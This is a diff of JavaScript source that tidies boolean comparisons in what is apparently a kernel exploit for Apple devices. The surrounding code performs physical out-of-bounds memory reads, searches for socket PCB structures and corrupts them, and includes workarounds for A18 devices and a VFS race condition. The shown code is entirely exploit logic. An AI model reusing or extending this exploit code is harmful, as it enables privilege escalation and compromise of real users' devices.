@@ -1244,7 +1244,7 @@
     mlock_dict[address] = undefined;
   }
   function find_and_corrupt_socket(memory_object, seeking_offset, read_buffer, write_buffer, target_inp_gencnt_list, do_read = true) {
-    if (do_read == true) {
+    if (do_read) {
       physical_oob_read_mo_with_retry(memory_object, seeking_offset, oob_size, oob_offset, read_buffer);
     }
     let search_start_idx = 0n;
@@ -1265,7 +1265,7 @@
       }
       search_start_idx += 0x400n;
     } while (found != 0n && search_start_idx < oob_size);
-    if (target_found == true) {
+    if (target_found) {
       LOG("[+] pcb_start_offset: " + pcb_start_offset.hex());
       let target_inp_gencnt = uread64(read_buffer + pcb_start_offset + 0x78n);
       LOG("[+] target_inp_gencnt: " + target_inp_gencnt.hex());
@@ -1282,7 +1282,7 @@
           break;
         }
       }
-      if (is_our_pcb == false) {
+      if (!is_our_pcb) {
         LOG(`[-] Found freed PCB Page!`);
         return -1n;
       }
@@ -1429,7 +1429,7 @@
         }
         // Skip mach_vm_deallocate (hangs) — let kernel cleanup on exit
         // Skip mach_port_deallocate too — can hang after VFS race
-        if (success == true) {
+        if (success) {
           break;
         }
       }
@@ -1445,7 +1445,7 @@
       if (is_a18_devices) {
         surface_munlock(wired_mapping, wired_mapping_size);
       }
-      if (success == true) {
+      if (success) {
         break;
       }
     }
@@ -1602,7 +1602,7 @@
       }
       sockets_release();
       kr = mach_vm_deallocate(mach_task_self(), search_mapping_address, search_mapping_size);
-      if (success == true) {
+      if (success) {
         break;
       }
     }
